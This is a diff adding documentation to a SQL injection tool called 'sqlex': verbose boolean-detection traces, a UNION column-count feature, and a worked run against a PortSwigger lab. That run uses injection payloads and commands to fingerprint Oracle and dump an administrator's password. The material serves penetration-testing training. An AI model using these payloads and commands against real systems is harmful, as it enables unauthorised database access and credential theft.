@@ -21,7 +21,8 @@
    - [ffuf + sqlex](#ffuf--sqlex)
    - [Burp Suite + sqlex](#burp-suite--sqlex)
    - [Full Automated Pipeline](#full-automated-pipeline)
-14. [Flag Reference](#flag-reference)
+14. [Worked Example: A Live Lab End to End](#worked-example-a-live-lab-end-to-end)
+15. [Flag Reference](#flag-reference)
 
 ---
 
@@ -165,6 +166,34 @@ sqlex -u "http://target/item?id=1" --dbms "Microsoft SQL Server"
 sqlex -u "http://target/item?id=1" --dbms Oracle
 ```
 
+### When boolean detection falls through
+
+A target that is plainly injectable by hand but comes back as time-based — or not at all —
+is worth one run at `-v 3`, which narrates the boolean phase payload by payload:
+
+```sh
+sqlex -u "http://target/filter?category=Gifts" -b -t B -v 3
+```
+
+```
+  [BOOL]  AND 01953=1953           no-split         true=200/7012B false=200/7012B
+  [BOOL] ' AND 09143=9143-- wXyW   split            Page Ratio
+  [BOOL] ' AND 09143=9143-- wXyW   unfingerprinted  no DBMS probe rendered both the true and the false page
+```
+
+Each payload passes three gates, and the trace names the one that rejected it:
+
+| Trace | Meaning | What usually fixes it |
+| --- | --- | --- |
+| `no-split` | true and false pages are identical | wrong break-out — the prefixes are tried in order, keep reading |
+| `unconfirmed` | the split did not reproduce under five control conditions | a noisy page; pin the comparison with `--string` / `--not-string` / `--code`, or `--text-only` |
+| `unfingerprinted` | the split is real but no DBMS probe rendered both pages | force it with `--dbms`; on a very small page the similarity floor is tight |
+
+A confirmed split that is thrown away at the fingerprint gate is the expensive case: the
+run silently falls through to time-based and costs several times what it should. `-v 3`
+is what makes that visible — the finding that motivated it is
+[FIXES #21](../lab-writeup/FIXES.md).
+
 ---
 
 ## Enumeration & Data Extraction
@@ -201,6 +230,85 @@ sqlex -u "http://target/item?id=1" -D shopdb -T users \
 sqlex -u "http://target/item?id=1" -D shopdb -T orders \
       --dump --start 51 --stop 100
 ```
+
+### Column count for a UNION attack
+
+A `UNION` only parses when both sides project the same number of columns, so the first
+step of any UNION attack is finding that number. `--union-cols` does it:
+
+```sh
+sqlex -u "http://target/filter?category=Gifts" -b --union-cols
+```
+
+```
+[INFO] query returns 3 columns
+[INFO] confirmed by both ramps: UNION SELECT padding = 3, highest in-range ORDER BY ordinal = 3
+[INFO] union payload: ' UNION SELECT NULL,NULL,NULL--
+```
+
+Two independent ramps run, and the answer is only reported as confirmed when they agree:
+
+- **UNION ramp** — widen `UNION SELECT NULL,NULL,…` until the query parses. The first
+  width that parses is the column count. This is the direct evidence: that payload is the
+  one that actually returns the extra row.
+- **ORDER BY ramp** — climb `ORDER BY 1`, `ORDER BY 2`, … until an ordinal is out of
+  range. The last in-range ordinal is the column count.
+
+They fail differently, which is the point of running both: `ORDER BY` gets through some
+filters that block the word `UNION`, and a back end that tolerates any ordinal will
+mislead the `ORDER BY` ramp while the `UNION` ramp stays honest. A disagreement is
+printed as a warning rather than averaged away, and `UNION` wins because it is the ramp
+whose payload returns data.
+
+`-v 2` shows every probe and why each one was rejected:
+
+```
+  [PROBE] ' UNION SELECT NULL--                          HTTP 500   5548 bytes  rejected (HTTP 500)
+  [PROBE] ' UNION SELECT NULL,NULL--                     HTTP 500   5548 bytes  rejected (HTTP 500)
+  [PROBE] ' UNION SELECT NULL,NULL,NULL--                HTTP 200   8195 bytes  accepted
+  [PROBE] ' ORDER BY 1--                                 HTTP 200   8119 bytes  accepted
+  [PROBE] ' ORDER BY 4--                                 HTTP 500   5548 bytes  rejected (HTTP 500)
+```
+
+A probe is rejected on a status code the base request did not return, on a DBMS error
+signature in the body, or — on targets that swallow their errors and answer 200 with an
+empty result set — on resembling the known-false page rather than the known-true one.
+The payload is stripped out of the body before the error signatures are matched, so a
+target that echoes the injected value back does not match on its own `SELECT`.
+
+### When it refuses
+
+A ramp only counts if it actually found a boundary. If every `ORDER BY` ordinal up to the
+ceiling is accepted, the ramp measured nothing and the count is withheld rather than
+reported as the ceiling:
+
+```
+[WARNING] --union-cols: no column count up to 30
+[WARNING] every ORDER BY ordinal was accepted, so the ramp never found a boundary; the ordinal is probably being parsed as an expression, not a column position
+[HINT] the confirmed vector ends with "", not a comment: the rest of the original statement still follows the injection point and no UNION will parse ahead of it. Retry with --suffix '-- ' (or '#').
+```
+
+That is the common case and the hint is usually the fix. When the injection point has more
+of the statement after it — `WHERE id = <inj> AND released=1` — a `UNION` spliced in ahead
+of the trailing clause will not parse at any width, and MySQL reads `ORDER BY 16 AND
+released=1` as ordering by an *expression*, so no ordinal is ever out of range. Forcing a
+comment terminator cuts the tail off and both ramps start measuring:
+
+```sh
+sqlex -u "http://target/product?id=1" -b --union-cols --suffix '-- '
+```
+
+`--union-cols-max` bounds both ramps (default 30). Notes:
+
+- The break-out and comment come from the confirmed injection vector, so `--union-cols`
+  runs after detection and needs no `--prefix`/`--suffix` of its own.
+- On Oracle the padding is emitted as `UNION SELECT NULL,… FROM DUAL`, because a bare
+  `SELECT` is a syntax error there.
+- It needs no boolean oracle, so it still works on a target where detection only
+  produced a time-based vector and inference would be too slow to be worth running.
+- The count is the *first* step of a UNION attack, not the whole attack: `sqlex` extracts
+  data by inference, not by UNION. What `--union-cols` gives you is the padded payload to
+  carry the attack on by hand.
 
 ### Speed up extraction
 
@@ -705,6 +813,98 @@ echo "[done] Results in $OUTDIR/"
 
 ---
 
+## Worked Example: A Live Lab End to End
+
+A full run against a real target, from "here is a URL" to data in hand. The target is a
+PortSwigger Web Security Academy lab — a product filter with an injectable `category`
+parameter, an Oracle back-end, and a credentials table whose name is randomised per lab
+instance. The complete transcript, the ground-truth cross-check and the fixes it forced
+are in [`lab-writeup/writeups/LAB-20.md`](../lab-writeup/writeups/LAB-20.md).
+
+**1. Confirm by hand first.** One quote and two conditions tell you whether it is worth a
+scan at all, and which direction the true/false split runs in:
+
+```sh
+B="https://target.example/filter?category="
+curl -s -o /dev/null -w '%{http_code} %{size_download}\n' "${B}Pets'"          # 500  2495
+curl -s -o /dev/null -w '%{http_code} %{size_download}\n' "${B}Pets'+AND+1=1--" # 200  9008
+curl -s -o /dev/null -w '%{http_code} %{size_download}\n' "${B}Pets'+AND+1=2--" # 200  3970
+```
+
+**2. Detect and fingerprint.** No `--dbms`, no `-t`, no anchors — let it choose:
+
+```sh
+sqlex -u "https://target.example/filter?category=Pets" -b --flush-session --threads 8 \
+      --banner --current-user --current-db
+```
+
+```
+[SUCCESS] 'category' is vulnerable
+  Backend  : Oracle
+  Technique: boolean-based blind
+  Title    : OR boolean-based blind - WHERE or HAVING clause
+[INFO] banner: 'Oracle Database 11g Express Edition Release 11.2.0.2.0 - 64bit Production'
+[INFO] current user: 'PETER'
+[INFO] current database: 'PETER'
+```
+
+On Oracle, "current database" is the schema owner; that is the name to pass to `-D`.
+
+**3. Walk the schema.** Each step reuses the session, so detection is not repeated:
+
+```sh
+sqlex -u "https://target.example/filter?category=Pets" -b --threads 8 -D PETER --tables
+sqlex -u "https://target.example/filter?category=Pets" -b --threads 8 \
+      -D PETER -T USERS_XRVGLY --columns --count
+```
+
+**4. Dump only what you need.** Naming columns with `-C` is not cosmetic — blind
+extraction costs roughly one request per bit, so dumping three columns instead of two is
+50% more traffic:
+
+```sh
+sqlex -u "https://target.example/filter?category=Pets" -b --threads 8 \
+      -D PETER -T USERS_XRVGLY -C USERNAME_TPESVP,PASSWORD_TZWTGJ --dump \
+      --report report.md
+```
+
+```
+[INFO] dumping table 'PETER.USERS_XRVGLY' (3 rows)
++-----------------+----------------------+
+| USERNAME_TPESVP | PASSWORD_TZWTGJ      |
++-----------------+----------------------+
+| administrator   | iwbhmukch2yrzunp6a0t |
+...
+```
+
+Rows also land in a CSV under the session directory, and `--report` writes a
+submission-ready markdown finding.
+
+**5. Re-run costs nothing.** Without `--flush-session` the same dump replays from the
+session file in a handful of requests, which is the cheap way to get the table back after
+you have closed the terminal.
+
+### Notes for remote targets
+
+- **Threads.** `--threads 8` against an internet target ran at roughly 4 requests per
+  second here — latency, not the tool, is the limit. Use `--delay`/`--stealth` where the
+  engagement requires pacing.
+- **`sqlex` has no UNION *extraction* technique.** `-t` covers boolean, error, time and
+  out-of-band; data always comes out by inference. `--union-cols` covers the first step of
+  a UNION attack — the column count — and hands you the padded payload, but reading rows
+  through that payload is a manual step. A lab written around a UNION attack is still
+  solvable end to end, blind; it just costs requests rather than a single crafted query.
+- **Reflected input.** If the application echoes the injected value back into the page,
+  the true/false pages differ by the payload as well as by the data. `sqlex` handles this
+  by classifying each response against the true and false reference pages rather than
+  against the original one; if a target is still noisy, pin the comparison explicitly with
+  `--string` / `--not-string` / `--code`, or use `--text-only`.
+- **`OR`-based vectors invert the intuition.** With `' OR <cond>--`, the page that looks
+  like the untouched page is the *false* one. Keep that in mind when picking an anchor
+  string by hand.
+
+---
+
 ## Flag Reference
 
 ### Target
@@ -782,6 +982,8 @@ echo "[done] Results in $OUTDIR/"
 | `--col` | `-C` | Columns (comma-sep) |
 | `--start` | | First row (1-based) |
 | `--stop` | | Last row |
+| `--union-cols` | | Column count of the vulnerable query (UNION attack step 1) |
+| `--union-cols-max` | | Highest width both ramps will probe (default 30) |
 
 ### Evasion
 
